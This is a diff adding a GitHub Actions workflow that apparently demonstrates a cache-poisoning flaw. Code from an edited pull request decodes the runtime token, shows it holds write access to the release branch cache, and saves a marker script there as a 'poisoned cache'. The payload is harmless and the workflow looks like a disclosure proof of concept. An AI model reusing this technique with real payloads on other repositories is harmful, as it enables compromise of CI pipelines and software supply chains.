@@ -1,0 +1,193 @@
+name: Base-branch cache write (executable payload)
+run-name: Base-branch cache write acw-1
+
+on:
+  pull_request:
+    branches:
+      - release
+    types: [edited]
+
+permissions: {}
+
+env:
+  CACHE_KEY: acw-key-01
+  CACHE_PATH: .cache-payload
+  EXPECTED_REF: refs/heads/release
+  MARKER: POISONED_CACHE_EXECUTED
+  MARKER_BYTES: "70"
+  MARKER_SHA256: 1258a5c8c249565478349da25bc98533221144e28afb25cedaa35d531b74993e
+
+jobs:
+  write-base-cache:
+    name: Write executable payload to base-branch cache
+    if: >-
+      github.repository == 'yellowrook1/ac-test-new' &&
+      github.event.action == 'edited'
+    runs-on: ubuntu-24.04
+    timeout-minutes: 5
+    steps:
+      - name: Show the runtime token grants cache write on the base branch
+        uses: actions/github-script@3a2844b7e9c422d3c10d287c895573f7108da1b3 # v9
+        env:
+          EXPECTED_CACHE_REF: refs/heads/release
+        with:
+          script: |
+            const crypto = require('node:crypto')
+
+            const required = (name) => {
+              const value = process.env[name]
+              if (typeof value !== 'string' || value.length === 0) {
+                throw new Error(`missing required runtime value ${name}`)
+              }
+              return value
+            }
+            const safeOrigin = (name) => {
+              const raw = process.env[name]
+              if (!raw) return null
+              const parsed = new URL(raw)
+              if (parsed.protocol !== 'https:' || parsed.username || parsed.password) {
+                throw new Error(`unexpected service URL in ${name}`)
+              }
+              return parsed.origin
+            }
+            const normalizeAc = (rawAc) => {
+              let entries = rawAc
+              if (typeof entries === 'string') entries = JSON.parse(entries)
+              if (!Array.isArray(entries)) throw new Error('cache claim ac is not an array')
+              return entries.map((entry) => {
+                if (entry === null || typeof entry !== 'object' || Array.isArray(entry)) {
+                  throw new Error('cache claim ac entry is not an object')
+                }
+                const scope = Object.hasOwn(entry, 'scope') ? entry.scope : entry.Scope
+                const permission = Object.hasOwn(entry, 'permission')
+                  ? entry.permission
+                  : entry.Permission
+                if (typeof scope !== 'string' || !Number.isInteger(permission)) {
+                  throw new Error('cache claim ac entry has no scope/permission')
+                }
+                return { scope, permission }
+              })
+            }
+
+            // Mask the per-job bearer under every encoding before anything is logged.
+            const token = required('ACTIONS_RUNTIME_TOKEN')
+            const base64Once = Buffer.from(token, 'utf8').toString('base64')
+            const base64Twice = Buffer.from(base64Once, 'utf8').toString('base64')
+            const base64urlOnce = Buffer.from(token, 'utf8').toString('base64url')
+            const base64urlTwice = Buffer.from(base64urlOnce, 'utf8').toString('base64url')
+            for (const secret of [token, base64Once, base64Twice, base64urlOnce, base64urlTwice]) {
+              core.setSecret(secret)
+            }
+            core.info('RUNTIME_TOKEN_MASKED=' + base64Twice)
+
+            const recoveredBase64 = Buffer.from(
+              Buffer.from(base64Twice, 'base64').toString('utf8'),
+              'base64',
+            ).toString('utf8')
+            const recoveredBase64url = Buffer.from(
+              Buffer.from(base64urlTwice, 'base64url').toString('utf8'),
+              'base64url',
+            ).toString('utf8')
+            if (recoveredBase64 !== token || recoveredBase64url !== token) {
+              throw new Error('token mask round-trip failed')
+            }
+
+            const pieces = token.split('.')
+            if (pieces.length !== 3 || !pieces[0] || !pieces[1] || !pieces[2]) {
+              throw new Error('runtime token is not a compact JWT')
+            }
+            const header = JSON.parse(Buffer.from(pieces[0], 'base64url').toString('utf8'))
+            const payload = JSON.parse(Buffer.from(pieces[1], 'base64url').toString('utf8'))
+            const ac = normalizeAc(payload.ac)
+            const expectedCacheRef = required('EXPECTED_CACHE_REF')
+            const writeEntries = ac.filter((entry) => (entry.permission & 2) === 2)
+            // The whole finding: pull-request-origin code holds a single write (permission 3)
+            // entry, and it is the base branch — not the isolated refs/pull/N/merge scope.
+            const exactBranchWrite =
+              writeEntries.length === 1 &&
+              writeEntries[0].scope === expectedCacheRef &&
+              writeEntries[0].permission === 3
+            const eventPull = context.payload.pull_request || {}
+            const eventHeadSha = eventPull.head?.sha || null
+            const eventMergeCommitSha = eventPull.merge_commit_sha || null
+            const runSha = process.env.GITHUB_SHA || null
+            const runRef = process.env.GITHUB_REF || null
+            // The run executes the forged head commit as the base branch ref.
+            const identityMatches =
+              eventPull.merged === true &&
+              eventHeadSha !== null &&
+              eventHeadSha === eventMergeCommitSha &&
+              runSha === eventMergeCommitSha &&
+              runRef === expectedCacheRef
+
+            const evidence = {
+              schema: 'base-branch-cache-write-evidence-v1',
+              runtimeEnvironment: {
+                actionsRuntimeTokenPresent: true,
+                actionsCacheUrlOrigin: safeOrigin('ACTIONS_CACHE_URL'),
+                actionsResultsUrlOrigin: safeOrigin('ACTIONS_RESULTS_URL'),
+              },
+              tokenMetadata: {
+                compactJwtSegments: pieces.length,
+                algorithm: typeof header.alg === 'string' ? header.alg : null,
+                type: typeof header.typ === 'string' ? header.typ : null,
+                expiresAt: Number.isFinite(payload.exp) ? payload.exp : null,
+                notBefore: Number.isFinite(payload.nbf) ? payload.nbf : null,
+                claimNames: Object.keys(payload).sort(),
+                sha256Prefix: crypto.createHash('sha256').update(token).digest('hex').slice(0, 16),
+                base64TwiceLength: base64Twice.length,
+                base64TwiceSha256Prefix: crypto
+                  .createHash('sha256')
+                  .update(base64Twice)
+                  .digest('hex')
+                  .slice(0, 16),
+                base64RoundTrip: recoveredBase64 === token,
+                base64urlRoundTrip: recoveredBase64url === token,
+              },
+              ac,
+              exactBranchWrite,
+              identity: {
+                eventAction: context.payload.action || null,
+                eventHeadSha,
+                eventMergeCommitSha,
+                eventMerged: eventPull.merged === true,
+                runSha,
+                runRef,
+                expectedRef: expectedCacheRef,
+                identityMatches,
+              },
+            }
+
+            core.info(`CACHE_WRITE_CLAIM=${JSON.stringify(evidence)}`)
+            if (!exactBranchWrite) {
+              core.setFailed('runtime token does not grant a single {base-branch, read+write} cache scope')
+            } else if (!identityMatches) {
+              core.setFailed('run identity does not match the forged merged-at-head PR')
+            }
+
+      - name: Write an executable payload into the cache path
+        shell: bash
+        run: |
+          set -euo pipefail
+          [[ "$GITHUB_REF" == "$EXPECTED_REF" ]]
+          [[ ! -e "$CACHE_PATH" ]]
+          umask 077
+          install -d -m 0700 -- "$CACHE_PATH"
+          printf '%s\n' \
+            '#!/bin/bash' \
+            'set -euo pipefail' \
+            "printf '%s\\n' '$MARKER'" \
+            > "$CACHE_PATH/proof.sh"
+          chmod 0555 -- "$CACHE_PATH/proof.sh"
+          [[ "$(stat -c '%s' -- "$CACHE_PATH/proof.sh")" == "$MARKER_BYTES" ]]
+          [[ "$(stat -c '%a' -- "$CACHE_PATH/proof.sh")" == '555' ]]
+          [[ "$(sha256sum "$CACHE_PATH/proof.sh" | cut -d' ' -f1)" == "$MARKER_SHA256" ]]
+          mapfile -t entries < <(find -P "$CACHE_PATH" -mindepth 1 -maxdepth 1 -printf '%f\n')
+          [[ "${#entries[@]}" -eq 1 && "${entries[0]}" == 'proof.sh' ]]
+
+      - name: Save the poisoned cache under the base-branch scope
+        uses: actions/cache/save@55cc8345863c7cc4c66a329aec7e433d2d1c52a9 # v6.1.0
+        with:
+          path: .cache-payload
+          key: acw-key-01
+          enableCrossOsArchive: false
